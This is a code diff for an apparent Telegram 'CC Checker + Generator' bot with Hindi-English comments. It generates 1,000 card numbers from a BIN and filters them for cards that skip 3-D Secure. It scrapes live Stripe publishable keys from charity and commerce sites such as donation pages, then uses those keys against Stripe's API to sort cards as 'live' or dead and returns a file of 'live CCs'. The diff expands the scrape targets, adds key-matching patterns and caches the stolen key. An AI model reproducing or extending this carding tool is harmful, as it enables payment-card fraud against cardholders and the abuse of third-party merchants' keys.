@@ -48,16 +48,40 @@ NON_VBV_PREFIXES = [
     "464899", "465817", "466735", "467653", "468571", "469489",
 ]
 
-# sites jinse pk_live scrape hoga
-SCRAPE_TARGETS = [
+# ─── Scrape Targets — 2 sets ──────────────────────────────────────
+SCRAPE_TARGETS_DEFAULT = [
     "https://www.savethemanatee.org/donate/",
-    "https://www.pff.com/membership",
-    "https://www.archiveofourown.org/donate",
-    "https://store.line.me/",
+    "https://donate.wikimedia.org/",
+    "https://www.khanacademy.org/donate",
+    "https://www.doctorswithoutborders.org/donate",
+    "https://www.aclu.org/donate",
+    "https://www.eff.org/donate",
+    "https://www.npr.org/",
+    "https://www.propublica.org/donate",
     "https://www.patreon.com/",
+    "https://www.medium.com/",
 ]
 
-user_state: dict[int, str] = {}
+SCRAPE_TARGETS_EXTRA = [
+    "https://www.plannedparenthood.org/donate",
+    "https://www.theatlantic.com/",
+    "https://www.change.org/",
+    "https://www.gofundme.com/",
+    "https://www.kickstarter.com/",
+    "https://www.indiegogo.com/",
+    "https://store.steampowered.com/",
+    "https://www.digitalocean.com/",
+    "https://www.namecheap.com/",
+    "https://www.squarespace.com/",
+    "https://www.shopify.com/",
+    "https://www.bigcartel.com/",
+    "https://www.memberful.com/",
+    "https://www.podia.com/",
+    "https://www.teachable.com/",
+]
+
+user_state:    dict[int, str]  = {}
+cached_pk_key: dict[str, str]  = {}  # global cache taaki baar baar scrape na ho
 
 # ─── Luhn ─────────────────────────────────────────────────────────
 def luhn_check(card_number: str) -> bool:
@@ -118,12 +142,9 @@ def check_vbv(card: str, bin_data: dict) -> str:
         return "non_vbv"
     if bin_data.get("prepaid"):
         return "non_vbv"
-    t = bin_data.get("type", "").lower()
-    s = bin_data.get("scheme", "").lower()
-    if t == "debit" and s in ["visa", "mastercard"]:
+    if bin_data.get("type", "").lower() == "debit" and bin_data.get("scheme", "").lower() in ["visa", "mastercard"]:
         return "likely_non_vbv"
-    brand = bin_data.get("brand", "").lower()
-    if any(x in brand for x in ["corporate", "business", "purchasing"]):
+    if any(x in bin_data.get("brand", "").lower() for x in ["corporate", "business", "purchasing"]):
         return "non_vbv"
     return "vbv"
 
@@ -149,88 +170,7 @@ async def bin_lookup(bin_number: str) -> dict:
         pass
     return {}
 
-# ─── Stripe pk_live Scraper ───────────────────────────────────────
-async def scrape_stripe_key(session: aiohttp.ClientSession, url: str) -> str | None:
-    try:
-        headers = {
-            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/120.0 Safari/537.36"
-        }
-        async with session.get(url, headers=headers, timeout=aiohttp.ClientTimeout(total=8)) as r:
-            if r.status == 200:
-                text = await r.text()
-                match = re.search(r'pk_live_[a-zA-Z0-9]{20,}', text)
-                if match:
-                    return match.group(0)
-    except Exception:
-        pass
-    return None
-
-async def get_stripe_key() -> str | None:
-    async with aiohttp.ClientSession() as session:
-        for url in SCRAPE_TARGETS:
-            key = await scrape_stripe_key(session, url)
-            if key:
-                return key
-    return None
-
-# ─── Stripe Gateway Check ─────────────────────────────────────────
-# Response code meanings
-LIVE_CODES   = {"card_declined", "insufficient_funds", "do_not_honor",
-                "transaction_not_allowed", "card_not_supported",
-                "currency_not_supported", "duplicate_transaction"}
-DEAD_CODES   = {"incorrect_number", "invalid_number", "invalid_expiry_month",
-                "invalid_expiry_year", "invalid_cvc", "expired_card",
-                "card_velocity_exceeded", "lost_card", "stolen_card"}
-
-async def stripe_check(session: aiohttp.ClientSession, card: dict, pk_key: str) -> dict:
-    """
-    Create Stripe PaymentMethod — agar bana toh card live format mein hai.
-    Decline codes se pata karo card exist karta hai ya nahi.
-    """
-    data = {
-        "type":                    "card",
-        "card[number]":            card["card"],
-        "card[exp_month]":         card["month"],
-        "card[exp_year]":          "20" + card["year"],
-        "card[cvc]":               card["cvv"],
-        "billing_details[name]":   "John Doe",
-    }
-    headers = {
-        "Authorization":  f"Bearer {pk_key}",
-        "Content-Type":   "application/x-www-form-urlencoded",
-        "User-Agent":     "Mozilla/5.0",
-    }
-    try:
-        async with session.post(
-            "https://api.stripe.com/v1/payment_methods",
-            data=data,
-            headers=headers,
-            timeout=aiohttp.ClientTimeout(total=10),
-        ) as r:
-            resp = await r.json()
-
-            # PaymentMethod bana — card tokenized — live
-            if r.status == 200 and resp.get("id"):
-                return {"status": "live", "msg": "CCN ✅ Charged"}
-
-            # Error response
-            err = resp.get("error", {})
-            code = err.get("code", "")
-            msg  = err.get("message", "unknown")
-
-            if code in LIVE_CODES:
-                return {"status": "live", "msg": f"CCN ✅ {msg[:40]}"}
-            elif code in DEAD_CODES:
-                return {"status": "dead", "msg": f"❌ {msg[:40]}"}
-            else:
-                return {"status": "unknown", "msg": f"⚠️ {msg[:40]}"}
-
-    except asyncio.TimeoutError:
-        return {"status": "unknown", "msg": "⚠️ Timeout"}
-    except Exception as e:
-        return {"status": "unknown", "msg": f"⚠️ {str(e)[:40]}"}
-
-# ─── Brand Detection ──────────────────────────────────────────────
+# ─── Brand ────────────────────────────────────────────────────────
 def detect_brand(number: str) -> str:
     n = number.replace(" ", "").replace("-", "")
     for brand, pattern in {
@@ -248,6 +188,102 @@ def detect_brand(number: str) -> str:
             return brand
     return "Unknown"
 
+# ─── Stripe Scraper ───────────────────────────────────────────────
+async def scrape_one(session: aiohttp.ClientSession, url: str) -> str | None:
+    try:
+        headers = {
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/120.0 Safari/537.36",
+            "Accept":     "text/html,application/xhtml+xml,*/*;q=0.8",
+        }
+        async with session.get(url, headers=headers, timeout=aiohttp.ClientTimeout(total=8)) as r:
+            if r.status == 200:
+                text = await r.text()
+                for pat in [
+                    r'pk_live_[a-zA-Z0-9]{20,100}',
+                    r'publishableKey["\s:=]+["\']?(pk_live_[a-zA-Z0-9]{20,100})',
+                    r'stripeKey["\s:=]+["\']?(pk_live_[a-zA-Z0-9]{20,100})',
+                    r'STRIPE_KEY["\s:=]+["\']?(pk_live_[a-zA-Z0-9]{20,100})',
+                    r'NEXT_PUBLIC_STRIPE["\s:=]+["\']?(pk_live_[a-zA-Z0-9]{20,100})',
+                ]:
+                    m = re.search(pat, text)
+                    if m:
+                        key = (m.group(1) if m.lastindex else m.group(0)).strip("\"' ")
+                        if key.startswith("pk_live_"):
+                            return key
+    except Exception:
+        pass
+    return None
+
+async def get_stripe_key(targets: list[str], progress_msg=None) -> dict:
+    """Returns {key, tried, found_at}"""
+    tried = 0
+    async with aiohttp.ClientSession() as session:
+        for url in targets:
+            tried += 1
+            if progress_msg:
+                try:
+                    await progress_msg.edit_text(
+                        f"🔑 *Stripe key dhundh raha hun...*\n\n"
+                        f"Sites tried: `{tried}/{len(targets)}`\n"
+                        f"Current: `{url[:45]}`",
+                        parse_mode="Markdown",
+                    )
+                except Exception:
+                    pass
+            key = await scrape_one(session, url)
+            if key:
+                return {"key": key, "tried": tried, "found_at": url}
+    return {"key": None, "tried": tried, "found_at": None}
+
+# ─── Stripe Gateway Check ─────────────────────────────────────────
+LIVE_CODES = {
+    "card_declined", "insufficient_funds", "do_not_honor",
+    "transaction_not_allowed", "card_not_supported",
+    "currency_not_supported", "duplicate_transaction",
+}
+DEAD_CODES = {
+    "incorrect_number", "invalid_number", "invalid_expiry_month",
+    "invalid_expiry_year", "invalid_cvc", "expired_card",
+    "lost_card", "stolen_card",
+}
+
+async def stripe_check(session: aiohttp.ClientSession, card: dict, pk_key: str) -> dict:
+    data = {
+        "type":                  "card",
+        "card[number]":          card["card"],
+        "card[exp_month]":       card["month"],
+        "card[exp_year]":        "20" + card["year"],
+        "card[cvc]":             card["cvv"],
+        "billing_details[name]": "John Doe",
+    }
+    headers = {
+        "Authorization": f"Bearer {pk_key}",
+        "Content-Type":  "application/x-www-form-urlencoded",
+        "User-Agent":    "Mozilla/5.0",
+    }
+    try:
+        async with session.post(
+            "https://api.stripe.com/v1/payment_methods",
+            data=data, headers=headers,
+            timeout=aiohttp.ClientTimeout(total=10),
+        ) as r:
+            resp = await r.json()
+            if r.status == 200 and resp.get("id"):
+                return {"status": "live", "msg": "Charged ✅"}
+            err  = resp.get("error", {})
+            code = err.get("code", "")
+            msg  = err.get("message", "unknown")[:40]
+            if code in LIVE_CODES:
+                return {"status": "live",    "msg": msg}
+            elif code in DEAD_CODES:
+                return {"status": "dead",    "msg": msg}
+            else:
+                return {"status": "unknown", "msg": msg}
+    except asyncio.TimeoutError:
+        return {"status": "unknown", "msg": "Timeout"}
+    except Exception as e:
+        return {"status": "unknown", "msg": str(e)[:40]}
+
 # ─── Parse / Build ────────────────────────────────────────────────
 def parse_cc_input(text: str) -> dict | None:
     parts   = re.split(r"[|\s/]+", text.strip())
@@ -262,20 +298,17 @@ def parse_cc_input(text: str) -> dict | None:
     }
 
 def build_result(parsed: dict, luhn: bool, bin_data: dict) -> str:
-    card   = parsed["card"]
-    masked = card[:6] + "x" * (len(card) - 10) + card[-4:]
-    b      = bin_data
-    vbv_s  = check_vbv(card, b)
-    lines  = [
-        f"💳 `{masked}`\n",
+    card  = parsed["card"]
+    b     = bin_data
+    lines = [
+        f"💳 `{card[:6]}{'x'*(len(card)-10)}{card[-4:]}`\n",
         f"**Luhn:** {'✅ Valid' if luhn else '❌ Invalid'}",
-        f"**3DS/VBV:** {vbv_label(vbv_s)}",
+        f"**3DS/VBV:** {vbv_label(check_vbv(card, b))}",
         f"**Brand:** {b.get('brand', detect_brand(card))}",
         f"**Scheme:** {b.get('scheme', '?').upper()}",
         f"**Type:** {b.get('type', '?').capitalize()}",
         f"**Prepaid:** {'Yes' if b.get('prepaid') else 'No'}\n",
-        f"**Expiry:** {parsed['month']}/{parsed['year']}",
-        f"**CVV:** {parsed['cvv']}\n",
+        f"**Expiry:** {parsed['month']}/{parsed['year']} | **CVV:** {parsed['cvv']}\n",
         f"**Bank:** {b.get('bank', {}).get('name', '?')}",
         f"**Country:** {b.get('country', {}).get('emoji', '')} "
             f"{b.get('country', {}).get('name', '?')} "
@@ -287,12 +320,15 @@ def build_result(parsed: dict, luhn: bool, bin_data: dict) -> str:
 def main_menu() -> InlineKeyboardMarkup:
     return InlineKeyboardMarkup([
         [
-            InlineKeyboardButton("🔍 Check CC",     callback_data="menu_chk"),
-            InlineKeyboardButton("⚙️ Generate BIN", callback_data="menu_gen"),
+            InlineKeyboardButton("🔍 Check CC",      callback_data="menu_chk"),
+            InlineKeyboardButton("⚙️ Generate BIN",  callback_data="menu_gen"),
         ],
         [
-            InlineKeyboardButton("🤖 Auto Mode",    callback_data="menu_auto"),
-            InlineKeyboardButton("ℹ️ Help",          callback_data="menu_help"),
+            InlineKeyboardButton("🤖 Auto Mode",     callback_data="menu_auto"),
+            InlineKeyboardButton("🔄 More Scrape",   callback_data="menu_scrape"),
+        ],
+        [
+            InlineKeyboardButton("ℹ️ Help",           callback_data="menu_help"),
         ],
     ])
 
@@ -320,37 +356,79 @@ async def button_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             "👾 *CC Checker + Generator Bot*\n━━━━━━━━━━━━━━━━━━━━━\nNeeche se option choose karo 👇",
             parse_mode="Markdown", reply_markup=main_menu(),
         )
+
     elif q.data == "menu_chk":
         user_state[uid] = "awaiting_chk"
         await q.edit_message_text(
             "🔍 *Check CC*\n\nCard bhejo:\n`4111111111111111|12|26|123`",
             parse_mode="Markdown", reply_markup=back_kb(),
         )
+
     elif q.data == "menu_gen":
         user_state[uid] = "awaiting_gen"
         await q.edit_message_text(
-            "⚙️ *Generate BIN*\n\nBIN bhejo (min 6 digits):\nExample: `414720`\n\n"
-            "Sirf Non-VBV + Live CCs file mein aayengi.",
+            "⚙️ *Generate BIN*\n\n"
+            "BIN bhejo (min 6 digits):\n`414720`\n\n"
+            "✅ Non-VBV filter\n"
+            "✅ Stripe gateway check\n"
+            "✅ Sirf pass wale file mein",
             parse_mode="Markdown", reply_markup=back_kb(),
         )
+
     elif q.data == "menu_auto":
         user_state[uid] = "awaiting_auto"
         await q.edit_message_text(
-            "🤖 *Auto Mode*\n\nBIN bhejo:\n"
-            "✅ 1000 CCs generate\n"
-            "✅ Non-VBV filter\n"
-            "✅ Live gateway check\n"
-            "✅ Pass wale file mein save",
+            "🤖 *Auto Mode*\n\n"
+            "BIN bhejo — full pipeline:\n"
+            "1️⃣ 1000 CCs generate\n"
+            "2️⃣ Luhn check\n"
+            "3️⃣ Non-VBV filter\n"
+            "4️⃣ Stripe key auto-scrape\n"
+            "5️⃣ Live gateway check\n"
+            "6️⃣ File mein sirf pass wale",
             parse_mode="Markdown", reply_markup=back_kb(),
         )
+
+    elif q.data == "menu_scrape":
+        # extra sites se scrape karo
+        await q.edit_message_text(
+            "🔄 *More Scrape*\n\n"
+            f"Extra {len(SCRAPE_TARGETS_EXTRA)} sites se Stripe key dhundhunga...",
+            parse_mode="Markdown",
+        )
+        prog_msg = await q.message.reply_text("🔑 Shuru ho raha hun...")
+        result   = await get_stripe_key(SCRAPE_TARGETS_EXTRA, progress_msg=prog_msg)
+
+        if result["key"]:
+            cached_pk_key["current"] = result["key"]
+            await prog_msg.edit_text(
+                f"✅ *Stripe Key Mili!*\n\n"
+                f"Sites tried: `{result['tried']}`\n"
+                f"Found at: `{result['found_at'][:50]}`\n"
+                f"Key: `{result['key'][:20]}...`\n\n"
+                f"Ab /gen ya Auto Mode use karo — yeh key use hogi.",
+                parse_mode="Markdown",
+                reply_markup=main_menu(),
+            )
+        else:
+            await prog_msg.edit_text(
+                f"❌ *Stripe Key Nahi Mili*\n\n"
+                f"Sites tried: `{result['tried']}`\n"
+                f"Koi bhi site pe key nahi thi.\n\n"
+                f"File bheji jayegi lekin gateway check nahi hoga.",
+                parse_mode="Markdown",
+                reply_markup=main_menu(),
+            )
+
     elif q.data == "menu_help":
         await q.edit_message_text(
             "ℹ️ *Help*\n━━━━━━━━━━━━━━━━━━━━━\n"
-            "🔍 *Check CC* — luhn + BIN + VBV\n"
-            "⚙️ *Generate* — BIN se 1000 CCs (Non-VBV + Live filter)\n"
-            "🤖 *Auto* — full auto pipeline\n"
+            "🔍 *Check CC* — single card check\n"
+            "⚙️ *Generate* — BIN se 1000 CCs, filtered\n"
+            "🤖 *Auto* — full pipeline\n"
+            "🔄 *More Scrape* — extra 15 sites se Stripe key dhundho\n"
             "━━━━━━━━━━━━━━━━━━━━━\n"
-            "`/chk` `/gen` `/auto`",
+            "`/chk` `/gen <bin>` `/auto <bin>`",
             parse_mode="Markdown", reply_markup=back_kb(),
         )
 
@@ -380,11 +458,7 @@ async def do_check(update: Update, text: str):
     msg      = await update.message.reply_text("🔍 Checking...")
     luhn     = luhn_check(parsed["card"])
     bin_data = await bin_lookup(parsed["card"])
-    await msg.edit_text(
-        build_result(parsed, luhn, bin_data),
-        parse_mode="Markdown",
-        reply_markup=main_menu(),
-    )
+    await msg.edit_text(build_result(parsed, luhn, bin_data), parse_mode="Markdown", reply_markup=main_menu())
 
 # ─── Auto Gen + Filter + Gateway ──────────────────────────────────
 async def do_gen(update: Update, raw_bin: str):
@@ -392,40 +466,21 @@ async def do_gen(update: Update, raw_bin: str):
         await update.message.reply_text("❌ BIN min 6 digits ka hona chahiye.")
         return
 
+    # Step 1
     msg = await update.message.reply_text(
-        f"⚙️ Starting pipeline for BIN `{raw_bin}`...\n\n"
-        f"Step 1/4: CCs generate ho rahi hain...",
+        f"1️⃣ BIN `{raw_bin}` se 1000 CCs generate ho rahi hain...",
         parse_mode="Markdown",
     )
-
-    # Step 1 — Generate
     batch = generate_batch(raw_bin, 1000)
 
-    # Step 2 — Luhn filter
-    await msg.edit_text(
-        f"⚙️ BIN `{raw_bin}`\n\nStep 2/4: Luhn check...",
-        parse_mode="Markdown",
-    )
+    # Step 2 — Luhn
+    await msg.edit_text(f"2️⃣ Luhn check chal raha hai...", parse_mode="Markdown")
     luhn_valid = [c for c in batch if luhn_check(c["card"])]
 
-    # Step 3 — BIN lookup + Non-VBV filter
-    await msg.edit_text(
-        f"⚙️ BIN `{raw_bin}`\n\nStep 3/4: BIN lookup + Non-VBV filter...",
-        parse_mode="Markdown",
-    )
-    bin_data = await bin_lookup(raw_bin)
+    # Step 3 — BIN + VBV
+    await msg.edit_text(f"3️⃣ BIN lookup + Non-VBV filter...", parse_mode="Markdown")
+    bin_data   = await bin_lookup(raw_bin)
     vbv_status = check_vbv(raw_bin + "0" * 10, bin_data)
-
-    if vbv_status == "vbv":
-        await msg.edit_text(
-            f"❌ BIN `{raw_bin}` VBV hai — koi CC save nahi hogi.\n"
-            f"Non-VBV BIN use karo.",
-            parse_mode="Markdown",
-            reply_markup=main_menu(),
-        )
-        return
-
-    non_vbv_cards = luhn_valid  # BIN level pe filter hua, sab same BIN ke hain
 
     scheme       = bin_data.get("scheme", "?").upper()
     card_type    = bin_data.get("type", "?").capitalize()
@@ -433,21 +488,50 @@ async def do_gen(update: Update, raw_bin: str):
     country_name = bin_data.get("country", {}).get("name", "?")
     country_flag = bin_data.get("country", {}).get("emoji", "")
 
-    # Step 4 — Stripe key scrape + gateway check
+    if vbv_status == "vbv":
+        await msg.edit_text(
+            f"❌ BIN `{raw_bin}` VBV hai.\n"
+            f"Non-VBV BIN use karo — koi file nahi bhejenge.",
+            parse_mode="Markdown", reply_markup=main_menu(),
+        )
+        return
+
+    non_vbv_cards = luhn_valid
+
+    # Step 4 — Stripe key
     await msg.edit_text(
-        f"⚙️ BIN `{raw_bin}`\n\n"
-        f"Step 4/4: Stripe key scraping + gateway check...\n"
-        f"Non-VBV cards: `{len(non_vbv_cards)}`\n"
-        f"Yeh thoda time lega ⏳",
+        f"4️⃣ Stripe key dhundh raha hun...\n"
+        f"(`{len(SCRAPE_TARGETS_DEFAULT)}` sites try karunga)",
         parse_mode="Markdown",
     )
 
-    pk_key = await get_stripe_key()
+    # cached key use karo agar pehle se hai
+    pk_result = None
+    if cached_pk_key.get("current"):
+        pk_result = {"key": cached_pk_key["current"], "tried": 0, "found_at": "cache"}
+    else:
+        pk_result = await get_stripe_key(SCRAPE_TARGETS_DEFAULT, progress_msg=msg)
+        if pk_result["key"]:
+            cached_pk_key["current"] = pk_result["key"]
 
+    pk_key     = pk_result["key"]
+    sites_tried = pk_result["tried"]
+    found_at   = pk_result["found_at"] or "—"
+    key_status  = (
+        f"✅ Mili (`{sites_tried}` sites try ki)\nFound: `{found_at[:40]}`"
+        if pk_key else
+        f"❌ Nahi Mili (`{sites_tried}` sites try ki)\n⚠️ Gateway check nahi hoga"
+    )
+
+    # Step 5 — Gateway check
     live_cards = []
 
     if pk_key:
-        # concurrent check — 10 at a time
+        await msg.edit_text(
+            f"5️⃣ Gateway check chal raha hai...\n"
+            f"Cards: `{len(non_vbv_cards)}`",
+            parse_mode="Markdown",
+        )
         semaphore = asyncio.Semaphore(10)
 
         async def check_one(session: aiohttp.ClientSession, card: dict):
@@ -458,75 +542,70 @@ async def do_gen(update: Update, raw_bin: str):
                 await asyncio.sleep(0.1)
 
         async with aiohttp.ClientSession() as session:
-            tasks = [check_one(session, c) for c in non_vbv_cards]
-            # process in chunks, update progress
+            tasks      = [check_one(session, c) for c in non_vbv_cards]
             chunk_size = 50
             for i in range(0, len(tasks), chunk_size):
-                chunk = tasks[i:i + chunk_size]
-                await asyncio.gather(*chunk)
-                await msg.edit_text(
-                    f"⚙️ BIN `{raw_bin}`\n\n"
-                    f"Gateway checking: `{min(i + chunk_size, len(tasks))}/{len(tasks)}`\n"
-                    f"Live found: `{len(live_cards)}`",
-                    parse_mode="Markdown",
-                )
+                await asyncio.gather(*tasks[i:i + chunk_size])
+                try:
+                    await msg.edit_text(
+                        f"5️⃣ Gateway checking...\n"
+                        f"`{min(i+chunk_size, len(tasks))}/{len(tasks)}` done\n"
+                        f"Live: `{len(live_cards)}`",
+                        parse_mode="Markdown",
+                    )
+                except Exception:
+                    pass
     else:
-        # pk_live nahi mila — Non-VBV wale hi save karo
-        await msg.edit_text(
-            f"⚠️ Stripe key scrape nahi hui — Non-VBV cards hi save ho rahe hain.",
-            parse_mode="Markdown",
-        )
+        # key nahi mili — Non-VBV save karo but clearly batao
         live_cards = non_vbv_cards
+        for c in live_cards:
+            c["gateway_msg"] = "No Gateway Check"
 
     # Build file
-    file_lines = [
+    gateway_used = "Yes" if pk_key else "No — Stripe key nahi mili"
+    file_lines   = [
         f"# BIN: {raw_bin}",
         f"# {scheme} | {card_type} | {bank_name}",
         f"# {country_flag} {country_name}",
         f"# VBV: {vbv_label(vbv_status)}",
-        f"# Stripe Key Used: {'Yes' if pk_key else 'No'}",
+        f"# Stripe Key Used: {gateway_used}",
+        f"# Sites Scraped: {sites_tried}",
         f"# Total Generated: {len(batch)}",
         f"# Non-VBV: {len(non_vbv_cards)}",
-        f"# Live (Passed): {len(live_cards)}",
-        f"# Format: CC|MM|YY|CVV|GATEWAY",
+        f"# Live / Saved: {len(live_cards)}",
+        f"# Format: CC|MM|YY|CVV|STATUS",
         "",
     ]
     for c in live_cards:
-        gw = c.get("gateway_msg", "Non-VBV")
-        file_lines.append(f"{c['card']}|{c['month']}|{c['year']}|{c['cvv']}|{gw}")
+        file_lines.append(f"{c['card']}|{c['month']}|{c['year']}|{c['cvv']}|{c.get('gateway_msg','')}")
 
     file_obj      = BytesIO("\n".join(file_lines).encode())
     file_obj.name = f"live_{raw_bin}.txt"
 
     summary = (
-        f"✅ *Pipeline Complete!*\n\n"
-        f"🔢 BIN: `{raw_bin}`\n"
+        f"✅ *Done! BIN `{raw_bin}`*\n\n"
         f"💳 {scheme} | {card_type}\n"
         f"🏦 {bank_name}\n"
         f"🌍 {country_flag} {country_name}\n"
-        f"🛡 {vbv_label(vbv_status)}\n"
-        f"🔑 Stripe Key: {'✅ Found' if pk_key else '❌ Not found'}\n\n"
+        f"🛡 {vbv_label(vbv_status)}\n\n"
+        f"🔑 *Stripe Key:* {key_status}\n\n"
         f"📊 *Results:*\n"
         f"Generated: `{len(batch)}`\n"
         f"Non-VBV: `{len(non_vbv_cards)}`\n"
-        f"✅ Live: `{len(live_cards)}`\n\n"
-        f"File neeche hai 👇"
+        f"{'✅ Live' if pk_key else '📁 Saved (No Gateway)'}: `{len(live_cards)}`"
     )
 
     await msg.delete()
     await update.message.reply_text(summary, parse_mode="Markdown", reply_markup=main_menu())
-
-    if live_cards:
-        await update.message.reply_document(
-            document=file_obj,
-            filename=f"live_{raw_bin}.txt",
-            caption=f"✅ {len(live_cards)} live CCs | BIN: {raw_bin}",
-        )
-    else:
-        await update.message.reply_text(
-            "⚠️ Koi live CC nahi mili is BIN se.\nDusra BIN try karo.",
-            reply_markup=main_menu(),
-        )
+    await update.message.reply_document(
+        document=file_obj,
+        filename=f"live_{raw_bin}.txt",
+        caption=(
+            f"✅ {len(live_cards)} live CCs | BIN: {raw_bin}"
+            if pk_key else
+            f"⚠️ {len(live_cards)} Non-VBV CCs | BIN: {raw_bin} | Gateway check nahi hua"
+        ),
+    )
 
 # ─── Commands ─────────────────────────────────────────────────────
 async def cmd_chk(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
